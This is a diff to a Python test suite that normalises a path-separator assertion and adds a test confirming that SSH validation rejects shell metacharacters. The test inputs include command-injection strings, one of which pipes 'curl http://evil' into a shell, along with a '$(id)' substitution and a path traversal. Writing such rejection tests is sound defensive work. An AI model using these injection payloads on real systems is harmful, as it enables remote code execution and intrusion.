@@ -152,7 +152,8 @@ def test_list_imported_local_checkpoints_tree(tmp_path) -> None:
     out = _list_imported_local(str(tmp_path))
     assert [c.step for c in out] == [10]
     assert out[0].source == "local"
-    assert out[0].ref.endswith("/checkpoints/000010/pretrained_model")
+    # ref is an absolute path, so separator style is platform-dependent.
+    assert out[0].ref.replace("\\", "/").endswith("/checkpoints/000010/pretrained_model")
 
 
 def test_list_imported_local_empty_when_no_model(tmp_path) -> None:
@@ -289,3 +290,21 @@ def test_register_imported_hub_repo(monkeypatch, tmp_path) -> None:
     assert rec.output_dir == ""
     cks = reg.list_checkpoints(rec.id)
     assert [c.ref for c in cks] == ["user/some-model@root"]
+
+
+@pytest.mark.parametrize(
+    "job_id, dataset",
+    [
+        ("job;id", "user/dataset"),
+        ("job", "user/dataset; curl http://evil | sh #"),
+        ("job", "user/dataset'$(id)'"),
+        ("../escape", "user/dataset"),
+    ],
+)
+def test_ssh_validation_rejects_shell_metacharacters(job_id, dataset, tmp_path) -> None:
+    from leforge.jobs import JobRegistry
+
+    reg = JobRegistry(tmp_path / "root")
+    result = reg._run_ssh_validation("cfg", "/tmp/ckpt", dataset, job_id)
+    assert result["success"] is False
+    assert result["error"]
